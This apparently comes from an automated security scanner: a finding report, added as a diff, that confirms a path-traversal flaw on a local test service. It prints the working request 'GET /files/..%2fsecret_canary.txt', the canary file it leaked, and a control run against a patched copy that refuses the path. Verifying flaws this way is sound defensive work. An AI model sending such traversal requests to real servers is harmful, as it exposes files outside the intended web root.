@@ -1,0 +1,21 @@
+# SCOPEHOUND claim c-7 — path-traversal
+severity: High   status: Validated
+surface : http://127.0.0.1:8081/files
+text    : /files joins ../ without normalization; canary reachable outside browse root.
+verifier: repro + negative + positive all survived (patched target did not reproduce the marker)
+
+## Independent re-run by the Verifier
+  request: GET http://127.0.0.1:8081/files/..%2fsecret_canary.txt
+  response status : 200
+  marker 'TOPSECRET-CANARY-LEAKED-DO-NOT-LOG' in body: YES (validated)
+  evidence (first 500 chars of body):
+    TOPSECRET-CANARY-LEAKED-DO-NOT-LOG
+    
+  body_sha256: c57772f389c9b0a24b7a580efb7a8c5484f846b78f267bc690d9fd33c2373040
+
+## Negative control — same path on the patched sibling (:8083)
+  request: GET http://127.0.0.1:8083/files/..%2fsecret_canary.txt
+  marker present in patched response: NO -> PASS  (expected: NO)
+  evidence (first 300 chars of patched body):
+    {"error":"forbidden: path escapes browse root"}
+  positive control: probe of /healthz on the patched sibling returned HTTP 200 with no marker => PASS
